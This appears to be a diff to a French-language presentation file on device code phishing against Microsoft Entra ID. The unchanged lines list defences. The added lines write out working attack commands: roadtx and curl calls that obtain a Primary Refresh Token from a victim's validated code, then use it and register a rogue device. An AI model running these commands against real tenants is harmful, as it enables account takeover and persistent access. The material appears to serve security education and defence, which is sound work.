@@ -40,5 +40,7 @@ sections:
       - "**Parade** : bloquer le flux device code par accès conditionnel, MFA résistante au phishing (FIDO2), sensibilisation."
   - titre: Outils
     points:
-      - "`ROADtools` et scripts OAuth pour le polling du jeton."
-      - "Page officielle : `microsoft.com/devicelogin` — l'attaque n'héberge rien."
+
+      - "`roadtx gettokens --device-code -c 29d9ed98-a469-4536-ade2-f981bc1d605e -r https://enrollment.manage.microsoft.com/` — affiche `https://microsoft.com/devicelogin` et un code, puis attend que la victime le valide (client « Microsoft Authentication Broker » : le jeton vaut un PRT)."
+      - "Sans roadtx : `curl -s -X POST https://login.microsoftonline.com/<tenant>/oauth2/v2.0/devicecode -d 'client_id=<client_id>&scope=offline_access%20user.read'`, puis `curl -s -X POST https://login.microsoftonline.com/<tenant>/oauth2/v2.0/token -d 'grant_type=urn:ietf:params:oauth:grant-type:device_code&client_id=<client_id>&device_code=<code>'` — `authorization_pending` tant que la victime n'a pas validé."
+      - "Ensuite : `roadtx describe` décode le jeton, `roadtx prtauth -c msgraph -r msgraph --prt <PRT> --prt-sessionkey <clé> --tokens-stdout` l'utilise, `roadtx device -n poste-fantome` enregistre un appareil."
